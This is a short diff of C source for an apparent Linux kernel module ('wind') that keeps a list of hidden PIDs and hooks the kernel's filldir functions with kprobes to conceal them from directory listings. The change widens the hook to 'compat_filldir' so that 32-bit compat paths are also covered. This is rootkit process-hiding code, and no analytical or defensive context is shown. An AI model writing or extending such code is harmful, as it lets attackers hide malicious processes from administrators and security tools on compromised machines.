@@ -40,7 +40,7 @@ static pid_t hidden_pids[MAX_HIDDEN_PIDS];
 static int   hidden_pid_count = 0;
 
 static const char dot_name[] = ".";
-#define HIDE_MAX_PROBES 2
+#define HIDE_MAX_PROBES 3
 static struct kprobe kp_filldir[HIDE_MAX_PROBES];
 static int kp_filldir_n;
 /* 诊断计数: 通过 /sys/module/wind/parameters/diag 读 */
@@ -52,7 +52,8 @@ static int filldir64_pre_handler(struct kprobe *p, struct pt_regs *regs);
 /* 延迟注册: 首次 hide_* 时设置符号并注册, 避免符号不可见时模块加载失败 */
 static int ensure_registered(void)
 {
-	static const char *const cands[] = { "filldir64", "filldir" };
+	static const char *const cands[] = { "filldir64", "filldir",
+					     "compat_filldir" };
 	int ret = -ENOENT;
 	int i;
 
